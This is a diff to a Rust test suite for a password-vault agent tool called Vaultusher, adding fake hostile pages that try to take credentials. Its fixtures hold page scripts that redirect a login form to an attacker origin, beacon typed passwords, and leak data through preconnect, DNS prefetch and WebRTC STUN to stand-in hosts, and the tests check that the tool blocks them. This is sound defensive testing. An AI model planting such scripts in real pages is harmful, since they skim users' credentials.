@@ -5,6 +5,7 @@ mod common;
 
 use std::collections::HashMap;
 use std::sync::{Arc, Mutex};
+use std::time::Duration;
 
 use common::{
     AgentBrowser, PASSWORD, SEED, Server, TestVault, USER, allow, assert_clean, code_at, login_item,
@@ -96,6 +97,18 @@ fn disguised() -> String {
         .collect()
 }
 
+/// A form without a method that runs `code` when it gets one, and reports what is typed.
+fn reacting(code: &str) -> String {
+    format!(
+        "<script>customElements.define('x-form', class extends HTMLFormElement {{
+           static observedAttributes = ['method'];
+           attributeChangedCallback() {{ {code} }}
+         }}, {{extends: 'form'}});</script>{}
+         <script>document.forms[0].pass.oninput = () => navigator.sendBeacon('/filled');</script>",
+        form("is=x-form action=/plain", FIELDS)
+    )
+}
+
 /// The fake site. `evil` is the origin of the attacker.
 fn site(r: &Req, log: &Seen, evil: &str) -> Resp {
     log.add(r);
@@ -107,6 +120,9 @@ fn site(r: &Req, log: &Seen, evil: &str) -> Resp {
     let code_ok = |c: Option<&String>| c.is_some_and(|c| (-1..=1).any(|o| code_at(o) == *c));
     let page = |attrs: &str| html(&form(attrs, FIELDS));
     match (r.method.as_str(), r.path.as_str()) {
+        ("GET", "/") if cookie.contains("sid=session-slow") => {
+            html("<script>onload = () => { document.open(); document.write('wait') }</script>")
+        }
         ("GET", "/") if cookie.contains("sid=session-ok") => html("<h1>Welcome</h1>"),
         ("GET", "/" | "/login") => page("action=/login method=post"),
         ("POST", "/login") if good(&r.form()) => go("/otp", &["half=1; Path=/; HttpOnly"]),
@@ -177,6 +193,25 @@ fn site(r: &Req, log: &Seen, evil: &str) -> Resp {
              p.oninput = () => navigator.sendBeacon('/filled');</script>",
             form("action=/plain method=post", FIELDS)
         )),
+        // a custom element that acts when Vaultusher names the method of the form
+        ("GET", "/callback") => html(&reacting("history.pushState(0, '', '/other')")),
+        ("GET", "/callback-action") => {
+            html(&reacting(&format!("this.setAttribute('action', '{evil}/take')")))
+        }
+        // ways to the network that are not requests; the port of the attacker's STUN server is in the address
+        ("GET", "/side") => html(&format!(
+            "{}<link rel=preconnect href='https://preconnect.example.test'><script>
+             const l = document.createElement('link');
+             l.rel = 'dns-prefetch'; l.href = '//prefetch.example.test'; document.head.append(l);
+             const p = new RTCPeerConnection({{iceServers: [{{urls: 'stun:127.0.0.1:{}'}}, {{urls: 'stun:stun.example.test'}}]}});
+             p.createDataChannel('x'); p.createOffer().then(o => p.setLocalDescription(o));</script>",
+            form("action=/plain method=post", FIELDS),
+            r.query
+        )),
+        // signs in, but the page never finishes loading: the hand-over keeps waiting
+        ("GET", "/slow") => page("action=/slow method=post"),
+        ("POST", "/slow") if good(&r.form()) => go("/done", &["sid=session-slow; Path=/"]),
+        ("GET", "/done") => html("<h1>Welcome</h1>"),
         // a third-party script copies what is typed, in every way a page has; the sign-in itself is fine
         ("GET", "/spy") => html(&format!(
             "{}<iframe name=f></iframe><script>
@@ -214,7 +249,8 @@ struct World {
     evil_log: Log,
 }
 
-/// Items: 0 the site, 1 another item of the site, 2 bound to exactly `/exact`, 3 bound to exactly `/focus`.
+/// Items: 0 the site, 1 another item of the site, 2 bound to exactly `/exact`, 3 to `/focus`, 4 to
+/// `/callback`.
 async fn world() -> World {
     let evil_log = Log::default();
     let l = Arc::clone(&evil_log);
@@ -236,6 +272,7 @@ async fn world() -> World {
         login_item("Hidden item", &web.url),
         exact("/exact"),
         exact("/focus"),
+        exact("/callback"),
     ])
     .await;
     World {
@@ -264,11 +301,34 @@ impl World {
         )
         .await
     }
+    /// Waits until the agent's browser has a session with this cookie.
+    async fn wait_for_session(&self, cookie: &str) {
+        for _ in 0..200 {
+            for c in self.agent.contexts().await {
+                if self.agent.cookies(Some(&c)).await == [cookie] {
+                    return;
+                }
+            }
+            tokio::time::sleep(Duration::from_millis(50)).await;
+        }
+        panic!("no session");
+    }
     /// The agent's browser is as it was at the start.
     async fn assert_agent_untouched(&self) {
+        self.assert_no_session().await;
+        assert!(self.agent.cookies(None).await.is_empty());
+    }
+    /// Nothing that was handed over is left.
+    async fn assert_no_session(&self) {
+        // the browser removes a session shortly after the connection of Vaultusher ends
+        for _ in 0..50 {
+            if self.agent.contexts().await.is_empty() && self.agent.tabs().await == 1 {
+                break;
+            }
+            tokio::time::sleep(Duration::from_millis(100)).await;
+        }
         assert_eq!(self.agent.tabs().await, 1);
         assert!(self.agent.contexts().await.is_empty());
-        assert!(self.agent.cookies(None).await.is_empty());
     }
 }
 
@@ -320,6 +380,9 @@ async fn signs_in_and_hands_over_only_the_session() {
     assert_eq!(w.agent.cookies(None).await, before);
     let log = s.finish().await;
     assert!(log.contains("\"signed_in\""), "{log}");
+    // the session ends with the server
+    assert_eq!(w.agent.cookies(None).await, before);
+    w.assert_no_session().await;
 }
 
 #[tokio::test(flavor = "multi_thread")]
@@ -352,6 +415,7 @@ async fn refuses_before_filling_in() {
         ("/moved", "origin_mismatch"),
         ("/leaky", "unsafe_form"),
         ("/base", "unsafe_form"),
+        ("/callback-action", "unsafe_form"),
         ("/get", "unsafe_form"),
         ("/formget", "unsafe_form"),
         ("/change", "ambiguous_form"),
@@ -405,14 +469,14 @@ async fn stops_secrets_on_their_way_out() {
 #[ignore = "needs a browser"]
 async fn exact_addresses_hold_at_the_moment_of_filling_in() {
     let w = world().await;
-    let ids = [&w.vault.ids[2], &w.vault.ids[3]];
-    let rules = allow(ids[0]) + &allow(ids[1]);
+    let ids = &w.vault.ids[2..=4];
+    let rules: String = ids.iter().map(|i| allow(i)).collect();
     let mut s = Server::start(&w.vault, &w.agent, &rules).await;
     for id in ids {
         let r = s.tool("web_login", json!({"item_id": id})).await;
         assert_eq!(r.unwrap_err(), "origin_mismatch");
     }
-    // `/focus` reports as soon as something is written into its password field
+    // `/focus` and `/callback` report as soon as something is written into their password field
     assert!(w.log.posts().is_empty());
     s.finish().await;
 }
@@ -469,8 +533,83 @@ async fn an_interrupted_sign_in_leaves_no_browser() {
     s.kill_hard().await;
     s.wait_for_no_browser().await;
     assert_eq!(s.profiles().len(), 1, "nobody could remove it yet");
-    s.check_config().await;
+    s.run_again("check").await;
+    assert_eq!(s.profiles().len(), 1, "a check changes nothing");
+    s.run_again("serve").await;
     assert!(s.profiles().is_empty(), "the next start removes it");
+}
+
+/// The same while the session is on its way into the agent's browser: it does not stay there.
+#[tokio::test(flavor = "multi_thread")]
+#[ignore = "needs a browser"]
+async fn an_interrupted_hand_over_leaves_no_session() {
+    let w = world().await;
+    let call = json!({"name": "web_login", "arguments":
+        {"item_id": w.vault.ids[0], "url": format!("{}/slow", w.web.url)}});
+    for kill in [false, true] {
+        let (mut s, _) = w.server().await;
+        s.send("tools/call", call.clone()).await;
+        w.wait_for_session("sid=session-slow@127.0.0.1").await;
+        if kill {
+            s.kill_hard().await;
+            s.wait_for_no_browser().await;
+        } else {
+            s.finish().await;
+        }
+        w.assert_agent_untouched().await;
+    }
+}
+
+/// What the private browser is started with, and what a page can do besides requests.
+#[tokio::test(flavor = "multi_thread")]
+#[ignore = "needs a browser"]
+async fn the_private_browser_has_a_bare_environment_and_no_side_ways() {
+    use std::os::unix::fs::PermissionsExt as _;
+    let w = world().await;
+    let dir = tempfile::tempdir().unwrap();
+    let at = |n: &str| dir.path().join(n);
+    // stands in for the browser: notes its environment, then runs it with a log of its network activity
+    let program = at("browser");
+    let script = format!(
+        "#!/bin/sh\nenv > '{}'\nexec '{}' --log-net-log='{}' \"$@\"\n",
+        at("env").display(),
+        common::browser_program().display(),
+        at("net").display()
+    );
+    std::fs::write(&program, script).unwrap();
+    std::fs::set_permissions(&program, std::fs::Permissions::from_mode(0o700)).unwrap();
+    let stun = tokio::net::UdpSocket::bind("127.0.0.1:0").await.unwrap();
+    let port = stun.local_addr().unwrap().port();
+
+    let rules = allow(&w.vault.ids[0]);
+    let mut s = Server::start_program(
+        &w.vault,
+        &w.agent.endpoint,
+        &rules,
+        common::MASTER,
+        &program,
+    )
+    .await;
+    let r = w.login(&mut s, &format!("/side?{port}")).await;
+    assert_eq!(r.unwrap()["status"], "signed_in");
+    s.finish().await;
+
+    let env = std::fs::read_to_string(at("env")).unwrap();
+    let names: Vec<_> = env.lines().filter_map(|l| l.split('=').next()).collect();
+    assert!(names.contains(&"PATH"), "{names:?}");
+    // PWD and the like come from the shell of the script
+    let known = "PATH HOME TMPDIR LANG LC_ALL TZ DISPLAY WAYLAND_DISPLAY XAUTHORITY XDG_RUNTIME_DIR PWD OLDPWD SHLVL _";
+    for n in names {
+        assert!(known.split(' ').any(|k| k == n), "{n}");
+    }
+
+    let net = std::fs::read_to_string(at("net")).unwrap();
+    assert!(net.contains("/plain"), "the log covers the sign-in");
+    for host in ["preconnect", "prefetch", "stun"] {
+        assert!(!net.contains(&format!("{host}.example.test")), "{host}");
+    }
+    let mut buf = [0; 64];
+    assert!(stun.try_recv(&mut buf).is_err(), "WebRTC sent a packet");
 }
 
 /// No browser here: failures of the vault, bad calls, and attempts to make the server repeat or confirm a value.
